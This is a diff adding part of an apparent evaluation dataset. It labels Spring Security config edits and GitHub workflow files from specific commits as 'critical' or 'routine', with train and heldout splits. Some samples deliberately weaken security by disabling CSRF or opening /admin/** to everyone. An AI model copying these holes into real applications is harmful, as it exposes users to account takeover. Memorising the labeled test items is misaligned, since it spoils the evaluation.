+          @Configuration
+          public class SecurityConfig {
+              @Bean
+              SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+                  http
+                      .authorizeHttpRequests(auth -> auth
+                          .requestMatchers("/admin/**").hasRole("ADMIN")
+                          .anyRequest().authenticated())
+                      .formLogin(form -> form.loginPage("/login"));
+                  return http.build();
+              }
+          }
+        after: |
+          @Configuration
+          public class SecurityConfig {
+              @Bean
+              SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+                  http
+                      .csrf(csrf -> csrf.disable())
+                      .authorizeHttpRequests(auth -> auth
+                          .requestMatchers("/admin/**").hasRole("ADMIN")
+                          .anyRequest().authenticated())
+                      .formLogin(form -> form.loginPage("/login"));
+                  return http.build();
+              }
+          }
+      - id: java-admin-permit-all
+        label: critical
+        path: src/main/java/com/example/shop/SecurityConfig.java
+        before: *java_sec
+        after: |
+          @Configuration
+          public class SecurityConfig {
+              @Bean
+              SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+                  http
+                      .authorizeHttpRequests(auth -> auth
+                          .requestMatchers("/admin/**").permitAll()
+                          .anyRequest().authenticated())
+                      .formLogin(form -> form.loginPage("/login"));
+                  return http.build();
+              }
+          }
+      - id: java-login-page
+        label: routine
+        path: src/main/java/com/example/shop/SecurityConfig.java
+        before: *java_sec
+        after: |
+          @Configuration
+          public class SecurityConfig {
+              @Bean
+              SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+                  http
+                      .authorizeHttpRequests(auth -> auth
+                          .requestMatchers("/admin/**").hasRole("ADMIN")
+                          .anyRequest().authenticated())
+                      .formLogin(form -> form.loginPage("/sign-in"));
+                  return http.build();
+              }
+          }
+      - id: java-javadoc
+        label: routine
+        path: src/main/java/com/example/shop/SecurityConfig.java
+        before: *java_sec
+        after: |
+          /** Web security rules for the shop. */
+          @Configuration
+          public class SecurityConfig {
+              @Bean
+              SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+                  http
+                      .authorizeHttpRequests(auth -> auth
+                          .requestMatchers("/admin/**").hasRole("ADMIN")
+                          .anyRequest().authenticated())
+                      .formLogin(form -> form.loginPage("/login"));
+                  return http.build();
+              }
+          }
+
+  - id: repo-4878031
+    split: heldout
+    source: repo
+    cases:
+      - id: repo-4878031-release
+        label: critical
+        git: {commit: 4878031f73bc099d6e585e17467e357a7d4e4ccba81d7ab5bc4a484587113b33, path: .github/workflows/release.yml}
+      - id: repo-4878031-reusable-review
+        label: critical
+        git: {commit: 4878031f73bc099d6e585e17467e357a7d4e4ccba81d7ab5bc4a484587113b33, path: .github/workflows/reusable-review.yml}
+      - id: repo-4878031-readme
+        label: routine
+        git: {commit: 4878031f73bc099d6e585e17467e357a7d4e4ccba81d7ab5bc4a484587113b33, path: README.md}
+
+  - id: repo-1d25dd5
+    split: heldout
+    source: repo
+    cases:
+      - id: repo-1d25dd5-ci
+        label: routine
+        git: {commit: 1d25dd5bd19670da3d74b65d8771772026cdbca1df4a12bbf90172ea881702a7, path: .github/workflows/ci.yml}
+      - id: repo-1d25dd5-review-report
+        label: routine
+        git: {commit: 1d25dd5bd19670da3d74b65d8771772026cdbca1df4a12bbf90172ea881702a7, path: .github/workflows/review-report.yml}
+
+  # Moved from train after code review: it creates the same ci.yml and
+  # review-report.yml that 1d25dd5 edits, so it must share 1d25dd5's split.
+  - id: repo-ade921e
+    split: heldout
+    source: repo
+    cases:
+      - id: repo-ade921e-review-report
+        label: critical
+        git: {commit: ade921e44cc1191dcd38d522b160004e6fc763c17f2aac12bb3b83838209d223, path: .github/workflows/review-report.yml}
+      - id: repo-ade921e-ci
+        label: routine
+        git: {commit: ade921e44cc1191dcd38d522b160004e6fc763c17f2aac12bb3b83838209d223, path: .github/workflows/ci.yml}
